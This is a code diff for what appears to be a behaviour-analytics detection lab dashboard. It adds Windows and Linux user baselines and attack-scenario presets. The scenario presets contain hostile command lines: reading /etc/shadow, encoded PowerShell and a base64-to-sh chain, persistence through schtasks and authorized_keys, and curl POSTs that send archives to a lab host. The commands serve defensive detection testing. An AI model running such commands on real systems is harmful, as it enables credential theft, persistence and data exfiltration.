@@ -175,6 +175,388 @@ const PRESETS = {
   }
 };
 
+const WINDOWS_V3_18F_META = [
+  { key: "total_events", label: "total_events", step: "1", def: 12 },
+  { key: "logon_count", label: "logon_count", step: "1", def: 2 },
+  { key: "privileged_logon_count", label: "privileged_logon_count", step: "1", def: 0 },
+  { key: "failed_logon_count", label: "failed_logon_count (4625)", step: "1", def: 0 },
+  { key: "off_hours_events", label: "off_hours_events", step: "1", def: 0 },
+  { key: "is_weekend", label: "is_weekend (0/1)", step: "1", def: 0 },
+  { key: "avg_hour", label: "avg_hour", step: "0.01", def: 10.5 },
+  { key: "unique_processes", label: "unique_processes", step: "1", def: 5 },
+  { key: "process_diversity", label: "process_diversity [AUTO]", step: "0.0001", def: 0.4167, readonly: true },
+  { key: "unique_targets", label: "unique_targets", step: "1", def: 2 },
+  { key: "recon_or_admin_cmd_count", label: "recon_or_admin_cmd_count", step: "1", def: 0 },
+  { key: "object_access_denied_count", label: "object_access_denied_count", step: "1", def: 0 },
+  { key: "archive_or_nonbrowser_net_count", label: "archive_or_nonbrowser_net_count", step: "1", def: 0 },
+  { key: "admin_cmd_ratio", label: "admin_cmd_ratio [AUTO]", step: "0.0001", def: 0.0, readonly: true },
+  { key: "remote_or_explicit_logon_count", label: "remote_or_explicit_logon_count", step: "1", def: 0 },
+  { key: "persistence_or_account_mod_count", label: "persistence_or_account_mod_count", step: "1", def: 0 },
+  { key: "encoded_or_lolbin_count", label: "encoded_or_lolbin_count", step: "1", def: 0 },
+  { key: "unseen_process_count", label: "unseen_process_count", step: "1", def: 0 },
+];
+
+const LINUX_18F_META = [
+  { key: "total_events", label: "total_events", step: "1", def: 10 },
+  { key: "ssh_logon_count", label: "ssh_logon_count", step: "1", def: 1 },
+  { key: "sudo_exec_count", label: "sudo_exec_count", step: "1", def: 0 },
+  { key: "failed_auth_count", label: "failed_auth_count", step: "1", def: 0 },
+  { key: "off_hours_events", label: "off_hours_events", step: "1", def: 0 },
+  { key: "is_weekend", label: "is_weekend (0/1)", step: "1", def: 0 },
+  { key: "avg_hour", label: "avg_hour", step: "0.01", def: 10.5 },
+  { key: "unique_commands", label: "unique_commands", step: "1", def: 4 },
+  { key: "command_diversity", label: "command_diversity [AUTO]", step: "0.0001", def: 0.4, readonly: true },
+  { key: "unique_targets", label: "unique_targets", step: "1", def: 2 },
+  { key: "shell_recon_count", label: "shell_recon_count", step: "1", def: 0 },
+  { key: "sensitive_file_access_count", label: "sensitive_file_access_count", step: "1", def: 0 },
+  { key: "archive_transfer_count", label: "archive_transfer_count", step: "1", def: 0 },
+  { key: "admin_cmd_ratio", label: "admin_cmd_ratio [AUTO]", step: "0.0001", def: 0.0, readonly: true },
+  { key: "unseen_source_ip_count", label: "unseen_source_ip_count", step: "1", def: 0 },
+  { key: "persistence_or_account_mod_count", label: "persistence_or_account_mod_count", step: "1", def: 0 },
+  { key: "exec_from_temp_or_obfuscated_count", label: "exec_from_temp_or_obfuscated_count", step: "1", def: 0 },
+  { key: "unseen_command_count", label: "unseen_command_count", step: "1", def: 0 },
+];
+
+const WIN_V3_BASELINES = {
+  sim_win_u01: {
+    user_id: "sim_win_u01",
+    profile_baseline: "General_Staff",
+    label: "sim_win_u01 · General_Staff (Opsi A soffice + findstr)",
+    desc: "Simulasi sandbox Opsi W-1 (18F) akun staf umum: konversi Excel -> PDF (soffice.com), cek portal internal (msedge.exe --dump-dom), & verifikasi catatan.",
+    ranges: "Rentang Wajar 18F: total=8–18 | failed_logon=0 | obj_denied=0 | archive=0 | lolbin=0 | persist=0",
+    cmdline: '"C:\\Program Files\\LibreOffice\\program\\soffice.com" --headless --convert-to pdf C:\\UEBA-Lab\\Personal\\user_01\\reconciled_user_01.xlsx | "C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe" --headless --dump-dom http://127.0.0.1:8085/portal | findstr.exe VERIFIED C:\\UEBA-Lab\\Personal\\user_01\\work_notes.txt',
+    rules: ["60118", "67027"],
+    features: {
+      total_events: 12, logon_count: 1, privileged_logon_count: 0, failed_logon_count: 0,
+      off_hours_events: 0, is_weekend: 0, avg_hour: 10.25, unique_processes: 5,
+      process_diversity: 0.4167, unique_targets: 2, recon_or_admin_cmd_count: 0,
+      object_access_denied_count: 0, archive_or_nonbrowser_net_count: 0, admin_cmd_ratio: 0.0,
+      remote_or_explicit_logon_count: 0, persistence_or_account_mod_count: 0,
+      encoded_or_lolbin_count: 0, unseen_process_count: 0
+    }
+  },
+  sim_win_u02: {
+    user_id: "sim_win_u02",
+    profile_baseline: "General_Staff",
+    label: "sim_win_u02 · General_Staff (Laporan & Edge Portal)",
+    desc: "Simulasi sandbox 18F staf administrasi: rekonsiliasi CSV (sort.exe), perbandingan baseline (fc.exe), dan rendering portal lokal.",
+    ranges: "Rentang Wajar 18F: total=8–16 | failed_logon=0 | obj_denied=0 | remote_explicit=0 | lolbin=0",
+    cmdline: 'sort.exe C:\\UEBA-Lab\\Personal\\user_02\\work_metrics.csv /O C:\\UEBA-Lab\\Personal\\user_02\\sorted_user_02.csv | fc.exe C:\\UEBA-Lab\\Personal\\user_02\\work_notes.txt C:\\UEBA-Lab\\Personal\\user_02\\baseline_ref.txt | "C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe" --headless --dump-dom http://127.0.0.1:8085/portal',
+    rules: ["60118", "67027"],
+    features: {
+      total_events: 11, logon_count: 1, privileged_logon_count: 0, failed_logon_count: 0,
+      off_hours_events: 0, is_weekend: 0, avg_hour: 11.1, unique_processes: 5,
+      process_diversity: 0.4545, unique_targets: 2, recon_or_admin_cmd_count: 0,
+      object_access_denied_count: 0, archive_or_nonbrowser_net_count: 0, admin_cmd_ratio: 0.0,
+      remote_or_explicit_logon_count: 0, persistence_or_account_mod_count: 0,
+      encoded_or_lolbin_count: 0, unseen_process_count: 0
+    }
+  },
+  sim_win_u03: {
+    user_id: "sim_win_u03",
+    profile_baseline: "Privileged_Staff",
+    label: "sim_win_u03 · Privileged_Staff (IT Admin & Maintenance)",
+    desc: "Simulasi sandbox 18F akun admin Windows (Privileged_Staff) dengan toleransi profile-aware pada priv_ops_audit.ps1 & pemeriksaan layanan WazuhSvc.",
+    ranges: "Rentang Wajar Admin 18F: total=12–24 | priv_logon=1–4 | recon_admin<=8 | ratio<=0.40 | MITRE=0",
+    cmdline: 'powershell.exe -NoProfile -File C:\\UEBA-Lab\\Scripts\\priv_ops_audit.ps1 | sc.exe query WazuhSvc | robocopy.exe C:\\UEBA-Lab\\Shared\\Reports C:\\UEBA-Lab\\Shared\\Staging /L',
+    rules: ["60107", "67027"],
+    features: {
+      total_events: 22, logon_count: 2, privileged_logon_count: 2, failed_logon_count: 0,
+      off_hours_events: 22, is_weekend: 0, avg_hour: 18.66, unique_processes: 8,
+      process_diversity: 0.3636, unique_targets: 3, recon_or_admin_cmd_count: 5,
+      object_access_denied_count: 0, archive_or_nonbrowser_net_count: 0, admin_cmd_ratio: 0.2273,
+      remote_or_explicit_logon_count: 0, persistence_or_account_mod_count: 0,
+      encoded_or_lolbin_count: 0, unseen_process_count: 0
+    }
+  },
+  sim_win_u04: {
+    user_id: "sim_win_u04",
+    profile_baseline: "General_Staff",
+    label: "sim_win_u04 · General_Staff (Multi-App & Lembur)",
+    desc: "Simulasi sandbox 18F akun staf umum untuk pengujian jam lembur wajar (C-Benign) tanpa indikator High-Impact.",
+    ranges: "Rentang Wajar 18F: total=7–16 | off_hours boleh saat lembur bila High-Impact=0 & MITRE=0",
+    cmdline: 'findstr.exe VERIFIED C:\\UEBA-Lab\\Personal\\user_04\\work_notes.txt | ping.exe -n 2 127.0.0.1 | sort.exe C:\\UEBA-Lab\\Personal\\user_04\\work_metrics.csv /O C:\\UEBA-Lab\\Personal\\user_04\\sorted_user_04.csv',
+    rules: ["60118", "67027"],
+    features: {
+      total_events: 10, logon_count: 1, privileged_logon_count: 0, failed_logon_count: 0,
+      off_hours_events: 0, is_weekend: 0, avg_hour: 14.2, unique_processes: 4,
+      process_diversity: 0.4, unique_targets: 2, recon_or_admin_cmd_count: 0,
+      object_access_denied_count: 0, archive_or_nonbrowser_net_count: 0, admin_cmd_ratio: 0.0,
+      remote_or_explicit_logon_count: 0, persistence_or_account_mod_count: 0,
+      encoded_or_lolbin_count: 0, unseen_process_count: 0
+    }
+  },
+  sim_win_u05: {
+    user_id: "sim_win_u05",
+    profile_baseline: "General_Staff",
+    label: "sim_win_u05 · General_Staff (Dokumen & Portal)",
+    desc: "Simulasi sandbox 18F akun staf umum untuk uji skenario normal maupun Zero-Day Skenario D.",
+    ranges: "Rentang Wajar 18F: total=7–15 | lolbin=0 | persist=0 | archive=0",
+    cmdline: '"C:\\Program Files\\LibreOffice\\program\\soffice.com" --headless --convert-to pdf C:\\UEBA-Lab\\Personal\\user_05\\draft_user_05.docx | findstr.exe VERIFIED C:\\UEBA-Lab\\Personal\\user_05\\work_notes.txt',
+    rules: ["60118", "67027"],
+    features: {
+      total_events: 9, logon_count: 1, privileged_logon_count: 0, failed_logon_count: 0,
+      off_hours_events: 0, is_weekend: 0, avg_hour: 15.1, unique_processes: 4,
+      process_diversity: 0.4444, unique_targets: 2, recon_or_admin_cmd_count: 0,
+      object_access_denied_count: 0, archive_or_nonbrowser_net_count: 0, admin_cmd_ratio: 0.0,
+      remote_or_explicit_logon_count: 0, persistence_or_account_mod_count: 0,
+      encoded_or_lolbin_count: 0, unseen_process_count: 0
+    }
+  }
+};
+
+const WIN_V3_PRESETS = {
+  normal: WIN_V3_BASELINES.sim_win_u02,
+  normal_priv: WIN_V3_BASELINES.sim_win_u03,
+  benign_drift: {
+    user_id: "sim_win_u04",
+    profile_baseline: "General_Staff",
+    cmdline: 'findstr.exe VERIFIED C:\\UEBA-Lab\\Personal\\user_04\\work_notes.txt | "C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe" --headless --dump-dom http://127.0.0.1:8085/portal | sort.exe C:\\UEBA-Lab\\Personal\\user_04\\work_metrics.csv /O C:\\UEBA-Lab\\Personal\\user_04\\sorted_user_04.csv',
+    rules: ["60118", "67027"],
+    features: {
+      total_events: 14, logon_count: 1, privileged_logon_count: 0, failed_logon_count: 0,
+      off_hours_events: 14, is_weekend: 0, avg_hour: 19.25, unique_processes: 5,
+      process_diversity: 0.3571, unique_targets: 2, recon_or_admin_cmd_count: 0,
+      object_access_denied_count: 0, archive_or_nonbrowser_net_count: 0, admin_cmd_ratio: 0.0,
+      remote_or_explicit_logon_count: 0, persistence_or_account_mod_count: 0,
+      encoded_or_lolbin_count: 0, unseen_process_count: 0
+    }
+  },
+  scen_a: {
+    user_id: "sim_win_u01",
+    profile_baseline: "General_Staff",
+    cmdline: 'whoami /all | net localgroup administrators | net user | systeminfo | Get-Acl C:\\UEBA-Lab\\Restricted',
+    rules: ["67027", "92036"],
+    features: {
+      total_events: 19, logon_count: 1, privileged_logon_count: 0, failed_logon_count: 0,
+      off_hours_events: 0, is_weekend: 0, avg_hour: 13.4, unique_processes: 8,
+      process_diversity: 0.4211, unique_targets: 4, recon_or_admin_cmd_count: 5,
+      object_access_denied_count: 0, archive_or_nonbrowser_net_count: 0, admin_cmd_ratio: 0.2632,
+      remote_or_explicit_logon_count: 0, persistence_or_account_mod_count: 0,
+      encoded_or_lolbin_count: 0, unseen_process_count: 3
+    }
+  },
+  scen_b: {
+    user_id: "sim_win_u02",
+    profile_baseline: "General_Staff",
+    cmdline: "EID 4663 Object Access Denied C:\\UEBA-Lab\\Restricted\\payroll_master.csv | tar.exe -a -cf C:\\Temp\\report_archive_q4.zip C:\\UEBA-Lab\\Shared\\Reports",
+    rules: ["60109", "92039"],
+    features: {
+      total_events: 21, logon_count: 1, privileged_logon_count: 0, failed_logon_count: 0,
+      off_hours_events: 0, is_weekend: 0, avg_hour: 14.5, unique_processes: 7,
+      process_diversity: 0.3333, unique_targets: 4, recon_or_admin_cmd_count: 2,
+      object_access_denied_count: 2, archive_or_nonbrowser_net_count: 1, admin_cmd_ratio: 0.0952,
+      remote_or_explicit_logon_count: 0, persistence_or_account_mod_count: 0,
+      encoded_or_lolbin_count: 0, unseen_process_count: 2
+    }
+  },
+  scen_c: {
+    user_id: "sim_win_u04",
+    profile_baseline: "General_Staff",
+    cmdline: "EID 4625 Failed Logon from 100.64.0.99 | EID 4624 LogonType=3 IP=100.64.0.99 | whoami /all | net user | net use \\\\100.64.0.10\\IPC$",
+    rules: ["60122", "60204"],
+    features: {
+      total_events: 24, logon_count: 1, privileged_logon_count: 0, failed_logon_count: 5,
+      off_hours_events: 24, is_weekend: 0, avg_hour: 1.5, unique_processes: 7,
+      process_diversity: 0.2917, unique_targets: 4, recon_or_admin_cmd_count: 3,
+      object_access_denied_count: 0, archive_or_nonbrowser_net_count: 0, admin_cmd_ratio: 0.125,
+      remote_or_explicit_logon_count: 1, persistence_or_account_mod_count: 0,
+      encoded_or_lolbin_count: 0, unseen_process_count: 2
+    }
+  },
+  scen_d: {
+    user_id: "sim_win_u05",
+    profile_baseline: "General_Staff",
+    cmdline: 'powershell.exe -NoProfile -EncodedCommand RwBlAHQALQBEAGEAdABlAA== | tar.exe -a -cf C:\\Temp\\report_archive_q4.zip C:\\UEBA-Lab\\Personal\\user_05 | certutil.exe -f -encode C:\\Temp\\report_archive_q4.zip C:\\Temp\\sync_cache.b64 | schtasks.exe /create /tn SystemDiagSync /tr "cmd.exe /c exit 0" /sc DAILY /st 23:59 /f | curl.exe -s -X POST --data-binary @C:\\Temp\\report_archive_q4.zip http://100.64.0.99:8888/sync',
+    rules: ["60140", "92032", "92039", "92041"],
+    features: {
+      total_events: 28, logon_count: 1, privileged_logon_count: 0, failed_logon_count: 0,
+      off_hours_events: 28, is_weekend: 0, avg_hour: 23.2, unique_processes: 10,
+      process_diversity: 0.3571, unique_targets: 6, recon_or_admin_cmd_count: 2,
+      object_access_denied_count: 0, archive_or_nonbrowser_net_count: 2, admin_cmd_ratio: 0.0714,
+      remote_or_explicit_logon_count: 0, persistence_or_account_mod_count: 2,
+      encoded_or_lolbin_count: 2, unseen_process_count: 4
+    }
+  }
+};
+
+const LINUX_18F_BASELINES = {
+  sim_lin_u01: {
+    user_id: "sim_lin_u01",
+    profile_baseline: "Linux_Standard_User",
+    label: "sim_lin_u01 · Linux_Standard_User (Developer Git & Unittest)",
+    desc: "Simulasi sandbox Linux 18F akun developer standar: siklus Git, python3 -m unittest, dan pembacaan log aplikasi tanpa sudo.",
+    ranges: "Rentang Wajar Linux 18F: total=6–15 | sudo=0 | failed_auth=0 | temp_exec=0 | persist=0",
+    cmdline: "git status | python3 -m unittest discover -s tests | ls -la /home/lin_user01",
+    rules: ["80700", "5715"],
+    features: {
+      total_events: 10, ssh_logon_count: 1, sudo_exec_count: 0, failed_auth_count: 0,
+      off_hours_events: 0, is_weekend: 0, avg_hour: 10.5, unique_commands: 4,
+      command_diversity: 0.4, unique_targets: 2, shell_recon_count: 0,
+      sensitive_file_access_count: 0, archive_transfer_count: 0, admin_cmd_ratio: 0.0,
+      unseen_source_ip_count: 0, persistence_or_account_mod_count: 0,
+      exec_from_temp_or_obfuscated_count: 0, unseen_command_count: 0
+    }
+  },
+  sim_lin_u02: {
+    user_id: "sim_lin_u02",
+    profile_baseline: "Linux_Sudoer_Admin",
+    label: "sim_lin_u02 · Linux_Sudoer_Admin (SysAdmin & Maintenance)",
+    desc: "Simulasi sandbox Linux 18F akun sudoer sah (Linux_Sudoer_Admin) saat maintenance: sudo systemctl status, journalctl, dan cek ruang disk.",
+    ranges: "Rentang Wajar Admin 18F: total=10–24 | sudo<=6 | recon<=8 | ratio<=0.40 | MITRE=0",
+    cmdline: "sudo systemctl status ssh | sudo journalctl -n 20 --no-pager | df -h",
+    rules: ["5402", "80700"],
+    features: {
+      total_events: 18, ssh_logon_count: 1, sudo_exec_count: 4, failed_auth_count: 0,
+      off_hours_events: 18, is_weekend: 0, avg_hour: 20.1, unique_commands: 6,
+      command_diversity: 0.3333, unique_targets: 3, shell_recon_count: 2,
+      sensitive_file_access_count: 0, archive_transfer_count: 0, admin_cmd_ratio: 0.3333,
+      unseen_source_ip_count: 0, persistence_or_account_mod_count: 0,
+      exec_from_temp_or_obfuscated_count: 0, unseen_command_count: 0
+    }
+  },
+  sim_lin_u03: {
+    user_id: "sim_lin_u03",
+    profile_baseline: "Linux_Standard_User",
+    label: "sim_lin_u03 · Linux_Standard_User (Ops Health & Checksum)",
+    desc: "Simulasi sandbox Linux 18F akun operator standar: curl -I localhost, sha256sum arsip aplikasi, dan sinkronisasi lokal.",
+    ranges: "Rentang Wajar Linux 18F: total=6–14 | sudo=0 | archive=0 | temp_exec=0",
+    cmdline: "curl -s -I http://127.0.0.1:8000/api/health | sha256sum /home/lin_user03/app/artifact.tar.gz",
+    rules: ["80700"],
+    features: {
+      total_events: 9, ssh_logon_count: 1, sudo_exec_count: 0, failed_auth_count: 0,
+      off_hours_events: 0, is_weekend: 0, avg_hour: 14.3, unique_commands: 4,
+      command_diversity: 0.4444, unique_targets: 2, shell_recon_count: 0,
+      sensitive_file_access_count: 0, archive_transfer_count: 0, admin_cmd_ratio: 0.0,
+      unseen_source_ip_count: 0, persistence_or_account_mod_count: 0,
+      exec_from_temp_or_obfuscated_count: 0, unseen_command_count: 0
+    }
+  }
+};
+
+const LINUX_18F_PRESETS = {
+  normal: LINUX_18F_BASELINES.sim_lin_u01,
+  normal_priv: LINUX_18F_BASELINES.sim_lin_u02,
+  benign_drift: {
+    user_id: "sim_lin_u01",
+    profile_baseline: "Linux_Standard_User",
+    cmdline: "git status | python3 --version | ls -la /home/lin_user01",
+    rules: ["5715", "80700"],
+    features: {
+      total_events: 9, ssh_logon_count: 1, sudo_exec_count: 0, failed_auth_count: 0,
+      off_hours_events: 9, is_weekend: 0, avg_hour: 1.0, unique_commands: 4,
+      command_diversity: 0.4444, unique_targets: 1, shell_recon_count: 0,
+      sensitive_file_access_count: 0, archive_transfer_count: 0, admin_cmd_ratio: 0.0,
+      unseen_source_ip_count: 0, persistence_or_account_mod_count: 0,
+      exec_from_temp_or_obfuscated_count: 0, unseen_command_count: 0
+    }
+  },
+  scen_a: {
+    user_id: "sim_lin_u01",
+    profile_baseline: "Linux_Standard_User",
+    cmdline: "sudo -n -l | sudo -n cat /etc/shadow | id -a | cat /etc/passwd | ss -tulpn | find / -perm -4000",
+    rules: ["5401", "80710"],
+    features: {
+      total_events: 16, ssh_logon_count: 1, sudo_exec_count: 0, failed_auth_count: 2,
+      off_hours_events: 0, is_weekend: 0, avg_hour: 11.4, unique_commands: 7,
+      command_diversity: 0.4375, unique_targets: 4, shell_recon_count: 4,
+      sensitive_file_access_count: 0, archive_transfer_count: 0, admin_cmd_ratio: 0.25,
+      unseen_source_ip_count: 0, persistence_or_account_mod_count: 0,
+      exec_from_temp_or_obfuscated_count: 0, unseen_command_count: 4
+    }
+  },
+  scen_b: {
+    user_id: "sim_lin_u02",
+    profile_baseline: "Linux_Sudoer_Admin",
+    cmdline: "sudo cat /etc/shadow | sudo cat /etc/sudoers | sudo cat /home/lin_user01/.ssh/authorized_keys | tar -czf /tmp/.cache_sync.tar.gz /etc/passwd /etc/hosts",
+    rules: ["5402", "80720"],
+    features: {
+      total_events: 18, ssh_logon_count: 1, sudo_exec_count: 3, failed_auth_count: 0,
+      off_hours_events: 0, is_weekend: 0, avg_hour: 15.2, unique_commands: 6,
+      command_diversity: 0.3333, unique_targets: 4, shell_recon_count: 1,
+      sensitive_file_access_count: 3, archive_transfer_count: 1, admin_cmd_ratio: 0.2222,
+      unseen_source_ip_count: 0, persistence_or_account_mod_count: 0,
+      exec_from_temp_or_obfuscated_count: 0, unseen_command_count: 2
+    }
+  },
+  scen_c: {
+    user_id: "sim_lin_u01",
+    profile_baseline: "Linux_Standard_User",
+    cmdline: "Failed password for lin_user01 from 100.64.0.99 | Accepted password for lin_user01 from 100.64.0.99 | id -a | cat /etc/passwd | ss -tulpn",
+    rules: ["5760", "5715"],
+    features: {
+      total_events: 22, ssh_logon_count: 1, sudo_exec_count: 0, failed_auth_count: 5,
+      off_hours_events: 22, is_weekend: 0, avg_hour: 1.25, unique_commands: 6,
+      command_diversity: 0.2727, unique_targets: 4, shell_recon_count: 3,
+      sensitive_file_access_count: 0, archive_transfer_count: 0, admin_cmd_ratio: 0.1364,
+      unseen_source_ip_count: 1, persistence_or_account_mod_count: 0,
+      exec_from_temp_or_obfuscated_count: 0, unseen_command_count: 3
+    }
+  },
+  scen_d: {
+    user_id: "sim_lin_u03",
+    profile_baseline: "Linux_Standard_User",
+    cmdline: "/dev/shm/.kworker_sync | echo aWQ7IHVuYW1lIC1h | base64 -d | sh | crontab -l | echo '# sync-key-temp' >> ~/.ssh/authorized_keys | tar -czf /tmp/.cache_sync.tar.gz /etc/hosts | curl -s -X POST -F file=@/tmp/.cache_sync.tar.gz http://100.64.0.99:8888/sync",
+    rules: ["80790", "80791"],
+    features: {
+      total_events: 24, ssh_logon_count: 1, sudo_exec_count: 0, failed_auth_count: 0,
+      off_hours_events: 24, is_weekend: 0, avg_hour: 23.1, unique_commands: 9,
+      command_diversity: 0.375, unique_targets: 6, shell_recon_count: 1,
+      sensitive_file_access_count: 0, archive_transfer_count: 2, admin_cmd_ratio: 0.0417,
+      unseen_source_ip_count: 0, persistence_or_account_mod_count: 2,
+      exec_from_temp_or_obfuscated_count: 2, unseen_command_count: 5
+    }
+  }
+};
+
+const SCHEMA_SIM_CONFIG = {
+  windows_v25_16f: {
+    osType: "windows",
+    featureSchema: "v2.5_16f",
+    heading: "Vektor 16 Fitur Perilaku · Windows v2.5 (Rasio dihitung otomatis)",
+    defaultUser: "user_02",
+    adminUsers: ["user_03"],
+    profiles: [
+      { value: "General_Staff", label: "General_Staff" },
+      { value: "Privileged_Staff", label: "Privileged_Staff" }
+    ],
+    meta: FEATURE_META,
+    baselines: USER_BASELINES,
+    presets: PRESETS,
+    ratioInputs: ["total_events", "unique_processes", "admin_action_count", "doc_action_count"]
+  },
+  windows_v3_18f: {
+    osType: "windows",
+    featureSchema: "v3.0_18f",
+    heading: "Vektor 18 Fitur Perilaku · Windows v3.0 Opsi W-1 (Rasio dihitung otomatis)",
+    defaultUser: "sim_win_u02",
+    adminUsers: ["sim_win_u03"],
+    profiles: [
+      { value: "General_Staff", label: "General_Staff" },
+      { value: "Privileged_Staff", label: "Privileged_Staff" }
+    ],
+    meta: WINDOWS_V3_18F_META,
+    baselines: WIN_V3_BASELINES,
+    presets: WIN_V3_PRESETS,
+    ratioInputs: ["total_events", "unique_processes", "recon_or_admin_cmd_count"]
+  },
+  linux_18f: {
+    osType: "linux",
+    featureSchema: "v3.0_18f",
+    heading: "Vektor 18 Fitur Perilaku · Linux v3.0 Opsi W-1 (Rasio dihitung otomatis)",
+    defaultUser: "sim_lin_u01",
+    adminUsers: ["sim_lin_u02"],
+    profiles: [
+      { value: "Linux_Standard_User", label: "Linux_Standard_User" },
+      { value: "Linux_Sudoer_Admin", label: "Linux_Sudoer_Admin" }
+    ],
+    meta: LINUX_18F_META,
+    baselines: LINUX_18F_BASELINES,
+    presets: LINUX_18F_PRESETS,
+    ratioInputs: ["total_events", "unique_commands", "sudo_exec_count", "shell_recon_count"]
+  }
+};
+
 const VIEW_LABELS = {
   dashboard: "Dashboard",
   fleet: "Armada Agent",
@@ -1431,31 +1813,65 @@ function closeFlyout() {
 }
 
 // ============================================================================
-// 2. FORM SIMULATOR 16 FITUR, AUTO-RATIO, & AUTO-SYNTHESIZER CLI
+// 2. FORM SIMULATOR MULTI-SKEMA (16F & 18F), AUTO-RATIO, & PANDUAN CLI ATOMIC
 // ============================================================================
+function getActiveSimSchemaKey() {
+  const el = document.getElementById("sim-schema-mode");
+  const val = el?.value || "windows_v25_16f";
+  return SCHEMA_SIM_CONFIG[val] ? val : "windows_v25_16f";
+}
+
+function getActiveSimConfig() {
+  return SCHEMA_SIM_CONFIG[getActiveSimSchemaKey()];
+}
+
 function recalculateSimulatorRatios() {
+  const schemaKey = getActiveSimSchemaKey();
   const tot = Math.max(1, parseFloat(document.getElementById("feat-total_events")?.value || "1"));
-  const uProc = Math.max(0, parseFloat(document.getElementById("feat-unique_processes")?.value || "0"));
-  const admAct = Math.max(0, parseFloat(document.getElementById("feat-admin_action_count")?.value || "0"));
-  const docAct = Math.max(0, parseFloat(document.getElementById("feat-doc_action_count")?.value || "0"));
 
-  const procDiv = Math.min(1.0, uProc / tot).toFixed(4);
-  const admRat = Math.min(1.0, admAct / tot).toFixed(4);
-  const docRat = Math.min(1.0, docAct / tot).toFixed(4);
+  if (schemaKey === "windows_v25_16f") {
+    const uProc = Math.max(0, parseFloat(document.getElementById("feat-unique_processes")?.value || "0"));
+    const admAct = Math.max(0, parseFloat(document.getElementById("feat-admin_action_count")?.value || "0"));
+    const docAct = Math.max(0, parseFloat(document.getElementById("feat-doc_action_count")?.value || "0"));
 
-  const elProc = document.getElementById("feat-process_diversity");
-  const elAdm = document.getElementById("feat-admin_ratio");
-  const elDoc = document.getElementById("feat-doc_ratio");
-  if (elProc) elProc.value = procDiv;
-  if (elAdm) elAdm.value = admRat;
-  if (elDoc) elDoc.value = docRat;
+    const elProc = document.getElementById("feat-process_diversity");
+    const elAdm = document.getElementById("feat-admin_ratio");
+    const elDoc = document.getElementById("feat-doc_ratio");
+    if (elProc) elProc.value = Math.min(1.0, uProc / tot).toFixed(4);
+    if (elAdm) elAdm.value = Math.min(1.0, admAct / tot).toFixed(4);
+    if (elDoc) elDoc.value = Math.min(1.0, docAct / tot).toFixed(4);
+    return;
+  }
+
+  if (schemaKey === "windows_v3_18f") {
+    const uProc = Math.max(0, parseFloat(document.getElementById("feat-unique_processes")?.value || "0"));
+    const reconCmd = Math.max(0, parseFloat(document.getElementById("feat-recon_or_admin_cmd_count")?.value || "0"));
+
+    const elProc = document.getElementById("feat-process_diversity");
+    const elAdm = document.getElementById("feat-admin_cmd_ratio");
+    if (elProc) elProc.value = Math.min(1.0, uProc / tot).toFixed(4);
+    if (elAdm) elAdm.value = Math.min(1.0, reconCmd / tot).toFixed(4);
+    return;
+  }
+
+  // linux_18f
+  const uCmd = Math.max(0, parseFloat(document.getElementById("feat-unique_commands")?.value || "0"));
+  const sudoCnt = Math.max(0, parseFloat(document.getElementById("feat-sudo_exec_count")?.value || "0"));
+  const reconCnt = Math.max(0, parseFloat(document.getElementById("feat-shell_recon_count")?.value || "0"));
+
+  const elCmdDiv = document.getElementById("feat-command_diversity");
+  const elAdm = document.getElementById("feat-admin_cmd_ratio");
+  if (elCmdDiv) elCmdDiv.value = Math.min(1.0, uCmd / tot).toFixed(4);
+  if (elAdm) elAdm.value = Math.min(1.0, (sudoCnt + reconCnt) / tot).toFixed(4);
 }
 
 function updateUserBaselineCard(userId) {
-  const b = USER_BASELINES[userId] || USER_BASELINES.user_02;
+  const cfg = getActiveSimConfig();
+  const b = cfg.baselines[userId] || cfg.baselines[cfg.defaultUser] || Object.values(cfg.baselines)[0];
   const titleEl = document.getElementById("ubase-title");
   const descEl = document.getElementById("ubase-desc");
   const rangeEl = document.getElementById("ubase-ranges");
+  if (!b) return;
   if (titleEl) titleEl.textContent = `Profil Baseline Normal: ${b.user_id} (${b.profile_baseline})`;
   if (descEl) descEl.textContent = b.desc;
   if (rangeEl) rangeEl.textContent = b.ranges;
@@ -1463,13 +1879,16 @@ function updateUserBaselineCard(userId) {
 
 function applyPresetObject(preset, labelText) {
   if (!preset) return;
-  document.getElementById("inp-user-id").value = preset.user_id;
-  document.getElementById("inp-profile").value = preset.profile_baseline;
+  const cfg = getActiveSimConfig();
+  const uidEl = document.getElementById("inp-user-id");
+  const profEl = document.getElementById("inp-profile");
+  if (uidEl) uidEl.value = preset.user_id;
+  if (profEl) profEl.value = preset.profile_baseline;
   document.getElementById("inp-cmdline").value = preset.cmdline;
   const rulesEl = document.getElementById("inp-rules");
   if (rulesEl) rulesEl.value = (preset.rules || []).join(", ");
 
-  FEATURE_META.forEach(f => {
+  cfg.meta.forEach(f => {
     const el = document.getElementById(`feat-${f.key}`);
     if (el && preset.features[f.key] !== undefined) {
       el.value = preset.features[f.key];
@@ -1477,20 +1896,103 @@ function applyPresetObject(preset, labelText) {
   });
   recalculateSimulatorRatios();
   updateUserBaselineCard(preset.user_id);
-  if (labelText) showToast(`Preset "${labelText}" dimuat ke form simulator.`, "info");
+  if (labelText) showToast(`Preset "${labelText}" (${cfg.featureSchema}) dimuat ke form simulator.`, "info");
 }
 
 function synthesizeCommandLineFromFeatures() {
-  const uid = document.getElementById("inp-user-id")?.value || "user_02";
-  const prof = document.getElementById("inp-profile")?.value || "General_Staff";
+  const schemaKey = getActiveSimSchemaKey();
+  const cfg = getActiveSimConfig();
+  const uid = document.getElementById("inp-user-id")?.value || cfg.defaultUser;
+  const prof = document.getElementById("inp-profile")?.value || cfg.profiles[0].value;
+  const cmds = [];
+  const rules = [];
+
+  if (schemaKey === "linux_18f") {
+    const failedAuth = parseFloat(document.getElementById("feat-failed_auth_count")?.value || "0");
+    const recon = parseFloat(document.getElementById("feat-shell_recon_count")?.value || "0");
+    const sens = parseFloat(document.getElementById("feat-sensitive_file_access_count")?.value || "0");
+    const arch = parseFloat(document.getElementById("feat-archive_transfer_count")?.value || "0");
+    const persist = parseFloat(document.getElementById("feat-persistence_or_account_mod_count")?.value || "0");
+    const tempExec = parseFloat(document.getElementById("feat-exec_from_temp_or_obfuscated_count")?.value || "0");
+    const unseenIp = parseFloat(document.getElementById("feat-unseen_source_ip_count")?.value || "0");
+
+    if (failedAuth >= 3 || unseenIp >= 1) {
+      cmds.push(`Failed password for lin_user01 from 100.64.0.99`, `Accepted password from 100.64.0.99`);
+      rules.push("5760", "5715");
+    }
